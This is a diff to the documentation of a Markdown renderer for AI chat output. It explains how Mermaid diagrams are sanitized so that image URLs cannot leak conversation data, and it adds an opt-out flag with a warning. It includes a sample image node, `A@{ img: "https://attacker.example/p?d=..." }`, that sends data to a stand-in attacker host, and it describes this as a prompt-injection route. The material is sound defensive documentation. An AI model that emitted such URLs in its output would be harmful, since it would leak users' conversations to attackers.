@@ -244,19 +244,27 @@ export default function ChatMessage({ content, isAIGenerated }) {
 
 ## Mermaid Diagrams
 
-Fenced `mermaid` code blocks are not rendered by the rehype pipeline: [`@streamdown/mermaid`](/docs/plugins/mermaid) draws them in the browser, and Mermaid can load images and other resources from URLs inside a diagram (`<img>` and `<a>` in labels, `A@{ img: "..." }` shapes, `click` and `link` directives, CSS `url(...)`).
+Fenced `mermaid` code blocks are not rendered by the rehype pipeline: [`@streamdown/mermaid`](/docs/plugins/mermaid) draws them in the browser, and Mermaid can load images from URLs inside a diagram (`<img>` in HTML labels, `A@{ img: "..." }` shapes, CSS in `themeCSS`) while it lays the diagram out, before anything is displayed.
 
-The restrictions you configure for Markdown apply to diagrams as well:
+When a `rehype-harden` entry in `rehypePlugins` restricts URLs (anything stricter than the allow-all `defaultRehypePlugins.harden`), diagrams follow it too:
 
-- Every `rehype-harden` entry in `rehypePlugins` (`harden` from `rehype-harden`, or `defaultRehypePlugins.harden`) is applied to the URLs in a diagram. Image and other resource URLs follow `allowedImagePrefixes`, `allowDataImages` and `defaultOrigin`; link URLs follow `allowedLinkPrefixes` and `allowedProtocols`.
-- [`urlTransform`](#url-transform) runs on diagram URLs too, after `rehype-harden`.
+- HTML labels are turned off, so tags in labels render as text. A diagram cannot turn them back on with `%%{init}%%` or frontmatter.
+- `A@{ img: "..." }` shapes whose URL fails `allowedImagePrefixes` are removed from the source before Mermaid renders it, and the node is drawn as a plain node.
+- Config and `style`/`classDef` statements that could request a URL (`url(...)`, `image-set`, `@import`, escapes) are removed.
+- The rendered SVG is checked again before it is displayed or downloaded: disallowed `img`/`image` elements are removed, and links that fail `allowedLinkPrefixes` become plain text.
 
-The diagram source is cleaned before Mermaid lays it out, because the browser requests an image as soon as Mermaid inserts it, and the rendered SVG is checked again before it is displayed, downloaded as SVG, or exported as PNG. A blocked image is removed, and a blocked link stays in the diagram as plain, unclickable text. Text that is not a URL attribute, such as `A[Visit https://example.com]`, is left alone.
+With the [prompt injection configuration](#protecting-against-prompt-injection) above, `A@{ img: "https://attacker.example/p?d=..." }` is dropped from the diagram and never requested.
 
-With the [prompt injection configuration](#protecting-against-prompt-injection) above, `A@{ img: "https://attacker.example/p?d=..." }` is dropped from the diagram and never requested. Changing `rehypePlugins` or `urlTransform` (for example when `isAIGenerated` changes) renders the diagram again with the new restrictions.
+To render diagrams exactly as Mermaid produces them, for example when a Content Security Policy already restricts `img-src`, opt out:
 
-<Callout type="info">
-  The restrictions live in `streamdown`, so they apply to any diagram plugin, whichever version of `@streamdown/mermaid` you use.
+```tsx
+<Streamdown mermaid={{ unsecureRawMermaidRender: true }}>
+  {markdown}
+</Streamdown>
+```
+
+<Callout type="warn">
+  With `unsecureRawMermaidRender`, a diagram can load an image from any URL, which can leak conversation data to an attacker who can influence model output.
 </Callout>
 
 ## Custom HTML Tags
